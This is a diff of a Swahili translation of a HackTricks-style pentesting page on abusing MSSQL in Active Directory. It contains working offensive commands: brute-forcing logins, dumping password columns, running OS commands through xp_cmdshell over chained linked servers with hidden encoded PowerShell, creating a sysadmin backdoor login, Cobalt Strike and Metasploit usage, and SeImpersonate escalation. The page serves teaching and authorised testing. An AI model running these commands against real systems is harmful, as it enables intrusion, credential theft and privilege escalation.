@@ -1,15 +1,16 @@
-# Unyanyasaji wa MSSQL AD
+# <span class="translation-source-anchor" id="mssql-ad-abuse"></span>Matumizi Mabaya ya MSSQL AD
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## **Uhesabu / Ugunduzi wa MSSQL**
+## <span class="translation-source-anchor" id="mssql-enumeration--discovery"></span>**Uhesabuji / Ugunduzi wa MSSQL**
 
 ### Python
 
-Tool ya [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) inategemea Impacket. Inaauni authentication kwa kutumia tiketi za Kerberos na mashambulizi kupitia minyororo ya linked-server.<sup>[[1]](#references)</sup>
+Zana ya [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) inategemea Impacket. Inaauni uthibitishaji kwa kutumia tiketi za Kerberos na mashambulizi kupitia minyororo ya seva zilizounganishwa.<sup>[[1]](#references)</sup>
 
 <figure><img src="https://raw.githubusercontent.com/ScorpionesLabs/MSSqlPwner/main/assets/interractive.png"></figure>
+  
 ```shell
 # Interactive mode
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
@@ -79,7 +80,9 @@ mssqlpwner hosts.txt brute -ul users.txt -pl passwords.txt
 mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 
 ```
-### Enumerating kutoka kwenye network bila domain session
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Kufanya uhesabuji kutoka kwenye mtandao bila kipindi cha kikoa
+
 ```
 
 # Interactive mode
@@ -87,14 +90,18 @@ mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
 
 ```
+
 ---
 ### PowerShell
 
-Moduli ya PowerShell [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) hutoa functions za discovery, auditing, na exploitation kwa mazingira ya SQL Server.<sup>[[2]](#references)</sup>
+Moduli ya PowerShell [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) hutoa vitendaji vya ugunduzi, ukaguzi na unyonyaji kwa mazingira ya SQL Server.<sup>[[2]](#references)</sup>
+
 ```bash
 Import-Module .\PowerupSQL.psd1
 ```
-### Kukusanya taarifa kutoka kwenye mtandao bila session ya domain
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session-1"></span>Kufanya uhesabuji kutoka kwenye mtandao bila kipindi cha kikoa
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -108,7 +115,9 @@ Get-Content c:\temp\computers.txt | Get-SQLInstanceScanUDP –Verbose –Threads
 #The discovered MSSQL servers must be on the file: C:\temp\instances.txt
 Get-SQLInstanceFile -FilePath C:\temp\instances.txt | Get-SQLConnectionTest -Verbose -Username test -Password test
 ```
-### Kukusanya taarifa kutoka ndani ya domain
+
+### <span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Kufanya uhesabuji ukiwa ndani ya kikoa
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -122,7 +131,7 @@ Get-SQLInstanceDomain | Get-SQLServerinfo -Verbose
 Invoke-SQLAuditWeakLoginPw
 
 # Search SPNs of common software and try the default creds
-Get-SQLServerDefaultLoginPw
+Get-SQLServerDefaultLoginPw 
 
 #Test connections with each one
 Get-SQLInstanceDomain | Get-SQLConnectionTestThreaded -verbose
@@ -133,9 +142,11 @@ Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose
 # Get DBs, test connections and get info in one line
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLServerInfo
 ```
-## Matumizi Mabaya ya Msingi ya MSSQL
 
-### Kufikia DB
+## <span class="translation-source-anchor" id="mssql-basic-abuse"></span>Matumizi Mabaya ya Msingi ya MSSQL
+
+### <span class="translation-source-anchor" id="access-db"></span>Fikia hifadhidata
+
 ```bash
 # List databases
 Get-SQLInstanceDomain | Get-SQLDatabase
@@ -159,29 +170,33 @@ Invoke-SQLDumpInfo -Verbose -Instance "dcorp-mssql"
 ## This won't use trusted SQL links
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLColumnSampleDataThreaded -Keywords "password" -SampleSize 5 | select instance, database, column, sample | ft -autosize
 ```
-### MSSQL RCE
 
-Huenda pia ikawezekana **kutekeleza amri** kwenye host ya MSSQL kupitia `xp_cmdshell`.<sup>[[5]](#references)</sup>
+### <span class="translation-source-anchor" id="mssql-rce"></span>Utekelezaji wa Msimbo wa Mbali (RCE) wa MSSQL
+
+Huenda pia ikawezekana **kutekeleza amri** kwenye seva pangishi ya MSSQL kupitia `xp_cmdshell`.<sup>[[5]](#references)</sup>
+
 ```bash
 Invoke-SQLOSCmd -Instance "srv.sub.domain.local,1433" -Command "whoami" -RawResults
 # Invoke-SQLOSCmd automatically checks if xp_cmdshell is enable and enables it if necessary
 ```
-Angalia ukurasa uliotajwa katika **sehemu ifuatayo ili kujifunza jinsi ya kufanya hivi manually.**
 
-### Mbinu za Msingi za Hacking ya MSSQL
+Angalia ukurasa uliotajwa katika **sehemu inayofuata ili kujua jinsi ya kufanya hivi mwenyewe.**
+
+### <span class="translation-source-anchor" id="mssql-basic-hacking-tricks"></span>Mbinu za Kimsingi za Udukuzi wa MSSQL
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/
 {{#endref}}
 
-## Trusted Links za MSSQL
+## <span class="translation-source-anchor" id="mssql-trusted-links"></span>Viungo Vinavyoaminika vya MSSQL
 
-Ikiwa instance moja ya MSSQL inaamini nyingine kupitia usanidi wa linked-server, mtumiaji aliye na permissions za kutosha anaweza **kutumia uhusiano huo wa trust kutekeleza queries kwenye instance nyingine**. Links hizi zinaweza kuunganishwa kwa mfululizo, na hivyo kufikia server iliyosanidiwa vibaya ambayo mtumiaji anaweza kutekeleza commands.<sup>[[3]](#references)</sup>
+Ikiwa mfano mmoja wa MSSQL unauamini mwingine kupitia usanidi wa seva zilizounganishwa, mtumiaji mwenye ruhusa za kutosha anaweza **kutumia uhusiano huo wa uaminifu kutekeleza hoja kwenye mfano mwingine**. Viungo hivi vinaweza kuunganishwa kwa mnyororo, na huenda vikafikia seva iliyosanidiwa vibaya ambayo mtumiaji anaweza kutekeleza amri juu yake.<sup>[[3]](#references)</sup>
 
-**Links kati ya databases hufanya kazi hata katika forest trusts.**
+**Viungo kati ya hifadhidata hufanya kazi hata katika amana za misitu tofauti.**
 
-### Matumizi Mabaya ya Powershell
+### <span class="translation-source-anchor" id="powershell-abuse"></span>Matumizi Mabaya ya PowerShell
+
 ```bash
 #Look for MSSQL links from an accessible instance
 Get-SQLServerLink -Instance dcorp-mssql -Verbose #Check for DatabaseLinkId > 0
@@ -213,51 +228,61 @@ Get-SQLQuery -Instance "sql.domain.io,1433" -Query 'EXEC(''sp_configure ''''xp_c
 ## If you see the results of @@selectname, it worked
 Get-SQLQuery -Instance "sql.rto.local,1433" -Query 'SELECT * FROM OPENQUERY("sql.rto.external", ''select @@servername; exec xp_cmdshell ''''powershell whoami'''''');'
 ```
+
 Zana nyingine inayoweza kutumika ni [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
 ```bash
 SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 # Cobalt Strike
 inject-assembly 4704 ../SharpCollection/SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 ```
+
 ### Metasploit
 
-Unaweza kuangalia kwa urahisi links zinazoaminika kwa kutumia Metasploit.
+Unaweza kuangalia kwa urahisi viungo vinavyoaminika kwa kutumia Metasploit.
+
 ```bash
 #Set username, password, windows auth (if using AD), IP...
 msf> use exploit/windows/mssql/mssql_linkcrawler
 [msf> set DEPLOY true] #Set DEPLOY to true if you want to abuse the privileges to obtain a meterpreter session
 ```
-Metasploit hujaribu kutumia vibaya function ya `OPENQUERY()` pekee. Ikiwa command execution kupitia `OPENQUERY()` itashindwa, jaribu njia ya `EXECUTE` **kwa manually**, kama ilivyoelezwa hapa chini.<sup>[[4]](#references)</sup>
 
-### Mwongozo - Openquery()
+Metasploit hujaribu kutumia vibaya tu kitendakazi cha `OPENQUERY()`. Ikiwa utekelezaji wa amri kupitia `OPENQUERY()` hautafaulu, jaribu njia ya `EXECUTE` **mwenyewe**, kama ilivyoelezwa hapa chini.<sup>[[4]](#references)</sup>
 
-Kutoka **Linux** unaweza kupata MSSQL console shell ukitumia **sqsh** na **mssqlclient.py.**
+### <span class="translation-source-anchor" id="manual---openquery"></span>Mwongozo - Openquery()
 
-Kutoka **Windows**, unaweza pia kupata links na kutekeleza commands manually ukitumia **MSSQL client kama vile** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
+Kutoka **Linux** unaweza kupata ganda la koni ya MSSQL kwa kutumia **sqsh** na **mssqlclient.py.**
 
-_Ingia kwa kutumia Windows authentication:_
+Kutoka **Windows**, unaweza pia kupata viungo na kutekeleza amri mwenyewe kwa kutumia **mteja wa MSSQL kama vile** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
 
-![Metasploit - Mwongozo - Openquery(): Ingia kwa kutumia Windows authentication](<../../images/image (808).png>)
+_Ingia kwa kutumia uthibitishaji wa Windows:_
 
-#### Tafuta Links Zinazoaminika
+![Metasploit - Mwongozo - Openquery(): Ingia kwa kutumia uthibitishaji wa Windows](<../../images/image (808).png>)
+
+#### <span class="translation-source-anchor" id="find-trustable-links"></span>Tafuta Viungo Vinavyoaminika
+
 ```sql
 select * from master..sysservers;
 EXEC sp_linkedservers;
 ```
-![Mwongozo - Openquery() - Tafuta trustable links: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-#### Tekeleza queries kwenye trustable link
+![Mwongozo - Openquery() - Tafuta Viungo Vinavyoaminika: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-Tekeleza queries kupitia link (mfano: tafuta links zaidi kwenye instance mpya inayoweza kufikiwa):
+#### <span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Tekeleza maswali kwenye kiungo kinachoaminika
+
+Tekeleza maswali kupitia kiungo (mfano: tafuta viungo zaidi katika tukio jipya linaloweza kufikiwa):
+
 ```sql
 select * from openquery("dcorp-sql1", 'select * from master..sysservers')
 ```
+
 > [!WARNING]
-> Angalia mahali ambapo alama za nukuu mbili na moja zimetumika; ni muhimu kuzitumia kwa njia hiyo.
+> Angalia mahali ambapo alama za nukuu mbili na moja zimetumika; ni muhimu kuzitumia hivyo.
 
-![Tafuta Viungo Vinavyoaminika - Tekeleza queries katika kiungo kinachoaminika: Angalia mahali ambapo alama za nukuu mbili na moja zimetumika; ni muhimu kuzitumia kwa njia hiyo](<../../images/image (643).png>)
+![Tafuta Viungo Vinavyoaminika - Tekeleza maswali kwenye kiungo kinachoaminika: Angalia mahali ambapo alama za nukuu mbili na moja zimetumika; ni muhimu kuzitumia hivyo](<../../images/image (643).png>)
 
-Unaweza kuendelea kupitia minyororo hii ya viungo vinavyoaminika mwenyewe.
+Unaweza kuendelea kufuatilia kwa mkono misururu hii ya viungo vinavyoaminika.
+
 ```sql
 # First level RCE
 SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''powershell -w hidden -enc blah''')
@@ -265,28 +290,31 @@ SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''p
 # Second level RCE
 SELECT * FROM OPENQUERY("<computer1>", 'select * from openquery("<computer2>", ''select @@servername; exec xp_cmdshell ''''powershell -enc blah'''''')')
 ```
-Ikiwa huwezi kutekeleza vitendo kama `exec xp_cmdshell` kupitia `OPENQUERY()`, jaribu kutumia mbinu ya `EXECUTE`.
 
-### Mwongozo - EXECUTE
+Ikiwa huwezi kutekeleza vitendo kama vile `exec xp_cmdshell` kupitia `OPENQUERY()`, jaribu mbinu ya `EXECUTE`.
 
-Unaweza pia kutumia vibaya trusted links kwa kutumia `EXECUTE`:
+### <span class="translation-source-anchor" id="manual---execute"></span>Mwongozo - EXECUTE
+
+Unaweza pia kutumia vibaya viungo vinavyoaminika kwa kutumia `EXECUTE`:
+
 ```bash
 #Create user and give admin privileges
 EXECUTE('EXECUTE(''CREATE LOGIN hacker WITH PASSWORD = ''''P@ssword123.'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 ```
-## Uongezaji wa Privilege wa Ndani
 
-**MSSQL service account** mara nyingi huwa na haki ya mtumiaji ya **`SeImpersonatePrivilege`**, ambayo huruhusu account hiyo ku-impersonate client baada ya authentication.
+## <span class="translation-source-anchor" id="local-privilege-escalation"></span>Kuongeza Haki za Mtumiaji wa Ndani
 
-Mkakati ambao waandishi wengi wamebuni ni kulazimisha huduma ya SYSTEM kufanya authentication kwenye huduma rogue au ya man-in-the-middle inayoundwa na attacker. Huduma hii rogue inaweza kisha ku-impersonate huduma ya SYSTEM wakati inapojaribu kufanya authentication.
+Akaunti ya huduma ya **MSSQL** mara nyingi huwa na haki ya mtumiaji ya **`SeImpersonatePrivilege`** , inayoiwezesha akaunti kuiga mteja baada ya uthibitishaji.
 
-[SweetPotato](https://github.com/CCob/SweetPotato) hukusanya mbinu kadhaa kati ya hizi na inaweza kutekelezwa kupitia amri ya Beacon ya `execute-assembly`.<sup>[[8]](#references)</sup>
+Mkakati ambao waandishi wengi wamebuni ni kulazimisha huduma ya SYSTEM kuthibitisha utambulisho wake kwa huduma hasidi au ya mtu-katikati ambayo mshambulizi ameunda. Kisha huduma hii hasidi inaweza kuiga huduma ya SYSTEM wakati inajaribu kuthibitisha utambulisho wake.
+
+[SweetPotato](https://github.com/CCob/SweetPotato) hukusanya mbinu kadhaa kati ya hizi na inaweza kutekelezwa kupitia amri ya `execute-assembly` ya Beacon.<sup>[[8]](#references)</sup>
 
 
 
-### SCCM Management Point NTLM Relay (OSD Secret Extraction)
-Angalia jinsi roles za default za SQL za **Management Points** za SCCM zinavyoweza kutumiwa vibaya ili kudump Network Access Account na secrets za Task-Sequence moja kwa moja kutoka kwenye site database:
+### <span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>Upelekaji Upya wa NTLM wa SCCM Management Point (Utoaji wa Siri za OSD)
+Angalia jinsi majukumu chaguomsingi ya SQL ya **Management Points** za SCCM yanavyoweza kutumiwa vibaya ili kutoa siri za Akaunti ya Ufikiaji wa Mtandao na Mfuatano wa Kazi moja kwa moja kutoka kwenye hifadhidata ya tovuti:
 
 {{#ref}}
 sccm-management-point-relay-sql-policy-secrets.md
@@ -296,9 +324,9 @@ sccm-management-point-relay-sql-policy-secrets.md
 
 - [1] [ScorpionesLabs – MSSqlPwner](https://github.com/ScorpionesLabs/MSSqlPwner)
 - [2] [NetSPI – PowerUpSQL](https://github.com/NetSPI/PowerUpSQL)
-- [3] [Microsoft Learn – Linked servers (Database Engine)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
-- [4] [Microsoft Learn – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
-- [5] [Microsoft Learn – xp_cmdshell server configuration option](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
+- [3] [Microsoft Learn – Seva zilizounganishwa (Injini ya Hifadhidata)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
+- [4] [Microsoft Jifunze – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
+- [5] [Microsoft Learn – chaguo la usanidi wa seva la xp_cmdshell](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
 - [6] [lefayjey – SharpSQLPwn](https://github.com/lefayjey/SharpSQLPwn)
 - [7] [HeidiSQL](https://www.heidisql.com)
 - [8] [CCob – SweetPotato](https://github.com/CCob/SweetPotato)
